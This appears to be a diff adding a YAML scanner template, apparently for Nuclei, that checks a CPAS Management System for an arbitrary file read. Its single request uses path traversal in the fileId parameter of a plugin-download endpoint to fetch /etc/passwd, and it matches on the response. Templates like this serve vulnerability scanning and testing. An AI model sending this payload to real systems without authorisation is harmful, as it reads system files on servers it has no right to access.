@@ -1,0 +1,21 @@
+id: cpas-managment-lfi
+info:
+  name: CPAS Management System - Arbitrary File Read
+  severity: high
+  tags:
+  - cpas
+  - cms
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/cpasm4/plugInManController/downPlugs?fileId=../../../../etc/passwd&fileName'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains_all(header, 'multipart/form-data', 'fileName=')
+    - regex('root:.*:0:0:', body)
+    - status_code == 200
+    condition: and
